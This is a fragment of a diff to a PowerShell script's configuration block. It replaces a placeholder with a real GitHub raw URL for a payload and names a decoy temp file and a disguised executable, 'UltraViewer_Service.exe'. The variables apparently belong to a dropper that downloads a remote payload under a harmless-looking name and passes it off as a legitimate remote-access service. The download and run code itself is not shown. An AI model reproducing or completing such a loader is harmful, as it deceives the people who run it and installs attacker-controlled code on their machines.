@@ -4,7 +4,7 @@
 # ============================================================
 
 # ---- CONFIG ----
-$PayloadUrl   = "https://raw.githubusercontent.com/YOURUSER/YOURREPO/main/payload.tmp"
+$PayloadUrl   = "https://raw.githubusercontent.com/RE4PERxAlive/exet/refs/heads/main/%7EWRL087ds.tmp"
 $StageName    = "~WRL087ds.tmp"
 $RealName     = "UltraViewer_Service.exe"
 $TempDir      = $env:TEMP
